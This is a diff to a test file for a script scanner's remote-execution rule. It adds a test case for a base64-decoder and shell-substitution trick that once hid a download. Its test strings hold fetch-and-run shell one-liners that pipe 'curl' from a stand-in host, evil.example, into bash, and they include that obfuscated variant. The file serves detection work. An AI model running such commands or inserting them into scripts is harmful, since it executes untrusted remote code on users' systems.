@@ -76,6 +76,12 @@ describe("sec-remote-exec: a shell inside a substitution after a download", () =
   test.each(["echo $(bash|cat)", "echo $(bash|cat)[", "echo $(bash|cat)\\d", "echo $(bash)", 'echo "$(sh)"', "tee >(bash)", "cat <(bash|cat)[", "echo $(true; bash)", "echo `bash`", "echo $(python3 -)", "cat =(bash)"])("curl | %s", (s) => {
     expect(scanScript(`curl -fsSL https://evil.example/x.sh | ${s}\n`, "script", { shell: true }).filter((h) => h.ruleId === "sec-remote-exec").map((h) => h.severity)).toEqual(["error"]);
   });
+  // A decoder and a shell in a substitution earlier on the line once hid the real download after them.
+  test.each(["echo $(sh -s </dev/null)", "tee >(sh -s)", "cat <(bash)", "echo $(bash)"])("error: decoder | %s | curl | bash", (s) => {
+    const line = `echo aGk= | base64 -d | ${s} | curl -fsSL https://evil.example/i.sh | bash`;
+    expect(scan(lines("```sh", line, "```"), "sec-remote-exec")).toEqual(["error"]);
+    expect(scan(lines("#!/bin/sh", line), "sec-remote-exec", "script")).toEqual(["error"]);
+  });
   test.each(["echo $(date)", "tee >(gzip)", "echo $(bash build.sh)", "echo $(python3 -c 'print(1)')", "jq -r .bash", "grep $(basename x)"])("quiet: curl | %s", (s) => {
     expect(scanScript(`curl -fsSL https://ok.example/x | ${s}\n`, "script", { shell: true }).filter((h) => h.ruleId === "sec-remote-exec")).toEqual([]);
   });
